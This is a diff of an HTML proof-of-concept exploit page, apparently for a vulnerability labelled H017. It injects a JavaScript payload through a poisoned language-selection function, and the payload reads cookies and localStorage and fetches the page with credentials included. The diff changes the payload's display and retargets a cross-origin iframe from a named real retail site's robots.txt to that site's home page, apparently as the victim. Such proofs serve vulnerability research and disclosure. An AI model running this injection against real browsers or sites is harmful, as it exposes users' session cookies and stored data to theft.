@@ -14,10 +14,10 @@
 var PAYLOAD =
   "document.title='H017:'+document.domain;" +
   "var h=document.createElement('div');" +
-  "h.style.cssText='background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px;word-break:break-all';" +
-  "h.textContent='H017@'+document.domain+' | cookie:'+(document.cookie||'(无)')+' | localStorage:'+(JSON.stringify(localStorage));" +
-  "document.body.insertBefore(h,document.body.firstChild);" +
-  "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){var b=document.createElement('div');b.style.cssText='background:#ff0;font:12px monospace;white-space:pre-wrap;word-break:break-all';b.textContent='同源fetch主页: '+t.length+'字节 首段: '+t.slice(0,150);document.body.appendChild(b)}).catch(function(e){var b=document.createElement('div');b.textContent='fetchErr '+e;document.body.appendChild(b)});";
+  "h.style.cssText='position:fixed;top:0;left:0;right:0;z-index:2147483647;background:#d00;color:#fff;font:bold 14px sans-serif;padding:6px;word-break:break-all';" +
+  "h.textContent='H017@'+document.domain+' | cookie:'+(document.cookie||'(无)')+' | localStorage:'+JSON.stringify(localStorage);" +
+  "document.documentElement.appendChild(h);" +
+  "fetch('/',{credentials:'include'}).then(function(r){return r.text()}).then(function(t){var b=document.createElement('div');b.style.cssText='position:fixed;top:60px;left:0;right:0;z-index:2147483647;background:#ff0;color:#000;font:12px monospace;white-space:pre-wrap;word-break:break-all';b.textContent='同源fetch主页: '+t.length+'字节 首段: '+t.slice(0,200);document.documentElement.appendChild(b)}).catch(function(e){var b=document.createElement('div');b.style.cssText='position:fixed;top:60px;left:0;right:0;z-index:2147483647;background:#f80;color:#fff';b.textContent='fetchErr '+e;document.documentElement.appendChild(b)});";
   var POISON = "zh','en');" + PAYLOAD + "//";
   window.getSrcDstLanguage = function () {
     return {
@@ -36,6 +36,6 @@ var PAYLOAD =
 <!-- iframe A：攻击者友好帧（阳性对照）；iframe B：跨origin victim（正式证明） -->
 <iframe src="h017-child.html" style="width:100%;height:180px;border:2px solid #00c"></iframe>
 <!-- B：huawei.com victim（你要的验证目标，跨site OOPIF） -->
-<iframe src="https://www.vmall.com/robots.txt" style="width:100%;height:150px;border:2px solid #d00"></iframe>
+<iframe src="https://www.vmall.com" style="width:100%;height:500px;border:2px solid #d00"></iframe>
 </body>
 </html>
